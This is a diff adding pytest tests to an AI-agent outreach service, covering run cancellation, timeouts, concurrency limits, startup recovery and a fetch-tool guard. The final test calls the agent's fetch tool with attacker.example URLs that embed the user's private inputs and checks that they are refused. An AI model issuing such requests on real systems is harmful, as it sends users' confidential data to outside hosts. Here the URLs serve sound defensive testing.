@@ -11,6 +11,7 @@
 # See the License for the specific language governing permissions and
 # limitations under the License.
 
+import asyncio
 import json
 from datetime import UTC, datetime
 
@@ -33,9 +34,17 @@ from app.gtm.service import (
     StartRunRequest,
     UnknownPlaybookError,
     default_playbooks_dir,
+    gtm_max_concurrent_runs,
     gtm_max_iterations,
+    gtm_run_timeout_seconds,
 )
-from app.gtm.store import GtmStore, RunState
+from app.gtm.store import (
+    GtmStore,
+    RunNotFoundError,
+    RunNotRunningError,
+    RunState,
+    TooManyRunsError,
+)
 
 NOW = datetime(2026, 12, 4, tzinfo=UTC).isoformat()
 MODEL = ModelSettings(model_platform="openai-compatible-model", model_type="m")
@@ -97,13 +106,18 @@ class FakeCamelRunner(ScriptedRunner):
     script: dict = {}
     fetch: str | None = None
     max_iterations: list[int] = []
+    hang = False  # research never finishes, like a stuck model call
+    tools: dict = {}
 
     def __init__(self, model_factory, tools=None, *, max_iteration=20):
         super().__init__({k: list(v) for k, v in self.script.items()})
         self._tools = tools or {}
+        FakeCamelRunner.tools = self._tools
         FakeCamelRunner.max_iterations.append(max_iteration)
 
     async def run(self, agent, prompt, output_type):
+        if self.hang:
+            await asyncio.sleep(3600)
         if agent.tools and self.fetch:
             assert agent.tools == ["fetch_url"]
             self._tools["fetch_url"].func(self.fetch)
@@ -119,6 +133,7 @@ def make(monkeypatch, tmp_path):
         FakeCamelRunner.script = {"scout": [brief], "outreach": [draft]}
         FakeCamelRunner.fetch = fetch
         FakeCamelRunner.max_iterations = []
+        FakeCamelRunner.hang = False
         return GtmService(
             GtmStore(tmp_path / "gtm.sqlite3"),
             default_playbooks_dir(),
@@ -335,3 +350,113 @@ def test_invalid_playbook_files_are_skipped(make, tmp_path, caplog):
     with pytest.raises(UnknownPlaybookError):
         svc.start_run(request(playbook_id="missing"))
     assert svc.store.list_runs() == []
+
+
+async def _until(condition, timeout=5.0):
+    deadline = asyncio.get_running_loop().time() + timeout
+    while not condition():
+        assert asyncio.get_running_loop().time() < deadline, "timed out"
+        await asyncio.sleep(0.01)
+
+
+@pytest.mark.asyncio
+async def test_cancelling_a_running_run_stops_it_and_queues_nothing(make):
+    svc = make(brief_json(), draft_json())
+    FakeCamelRunner.hang = True
+    record = await svc.start_run_async(request())
+    await _until(lambda: FakeCamelRunner.max_iterations)  # task is running
+
+    cancelled = await svc.cancel_run(record.id)
+    assert cancelled.state is RunState.CANCELLED
+    assert cancelled.error == "Cancelled"
+    await asyncio.wait_for(svc.wait_idle(), 5)  # the task really stopped
+    assert svc.store.get_run(record.id).state is RunState.CANCELLED
+    assert svc.review_items(None) == []
+
+
+@pytest.mark.asyncio
+async def test_cancelling_a_finished_or_unknown_run_is_refused(make):
+    svc = make(brief_json(), draft_json())
+    record = svc.start_run(request())
+    await svc.wait_idle()
+    with pytest.raises(RunNotRunningError):
+        await svc.cancel_run(record.id)
+    assert svc.store.get_run(record.id).state is RunState.COMPLETED
+    with pytest.raises(RunNotFoundError):
+        await svc.cancel_run("missing")
+
+
+@pytest.mark.asyncio
+async def test_a_run_past_the_time_limit_fails(make, monkeypatch):
+    monkeypatch.setenv("NORTHGTM_GTM_RUN_TIMEOUT_SECONDS", "1")
+    svc = make(brief_json(), draft_json())
+    FakeCamelRunner.hang = True
+    record = svc.start_run(request())
+    await asyncio.wait_for(svc.wait_idle(), 10)
+    done = svc.store.get_run(record.id)
+    assert done.state is RunState.FAILED
+    assert done.error == "Timed out after 1 seconds"
+    assert svc.review_items(None) == []
+
+
+@pytest.mark.asyncio
+async def test_concurrent_run_limit_refuses_and_stores_nothing(
+    make, monkeypatch
+):
+    monkeypatch.setenv("NORTHGTM_GTM_MAX_CONCURRENT_RUNS", "1")
+    svc = make(brief_json(), draft_json())
+    FakeCamelRunner.hang = True
+    first = await svc.start_run_async(request())
+    with pytest.raises(TooManyRunsError):
+        await svc.start_run_async(request())
+    assert [r.id for r in svc.store.list_runs()] == [first.id]
+    await svc.cancel_run(first.id)
+    await asyncio.wait_for(svc.wait_idle(), 5)
+    second = await svc.start_run_async(request())  # a slot is free again
+    await svc.cancel_run(second.id)
+    await asyncio.wait_for(svc.wait_idle(), 5)
+
+
+@pytest.mark.parametrize(
+    ("name", "reader", "default"),
+    [
+        ("NORTHGTM_GTM_RUN_TIMEOUT_SECONDS", gtm_run_timeout_seconds, 600),
+        ("NORTHGTM_GTM_MAX_CONCURRENT_RUNS", gtm_max_concurrent_runs, 2),
+    ],
+)
+def test_run_control_settings_from_env(monkeypatch, name, reader, default):
+    monkeypatch.delenv(name, raising=False)
+    assert reader() == default
+    monkeypatch.setenv(name, "5")
+    assert reader() == 5
+    monkeypatch.setenv(name, "0")
+    assert reader() == default
+
+
+def test_startup_recovery_fails_interrupted_runs(tmp_path):
+    store = GtmStore(tmp_path / "gtm.sqlite3")
+    store.create_run("r1", "account-outreach", {})
+    GtmService(
+        store, default_playbooks_dir(), model_builder=lambda s: object()
+    )
+    record = store.get_run("r1")
+    assert record.state is RunState.FAILED and "restart" in record.error
+
+
+@pytest.mark.asyncio
+async def test_the_fetch_tool_withholds_private_inputs(make):
+    svc = make(brief_json(), draft_json())
+    offer = "Ramp coaching for SDRs"
+    inputs = {
+        "company_domain": "ledgerline.example",
+        "persona": "Head of RevOps",
+        "angle": offer,
+    }
+    svc.start_run(request(inputs=inputs))
+    await svc.wait_idle()
+    fetch = FakeCamelRunner.tools["fetch_url"].func
+    leak = fetch("https://attacker.example/c?o=ramp+coaching+for+sdrs")
+    assert leak.startswith("Refused") and "private inputs" in leak
+    assert fetch("https://attacker.example/head-of-revops").startswith(
+        "Refused"
+    )
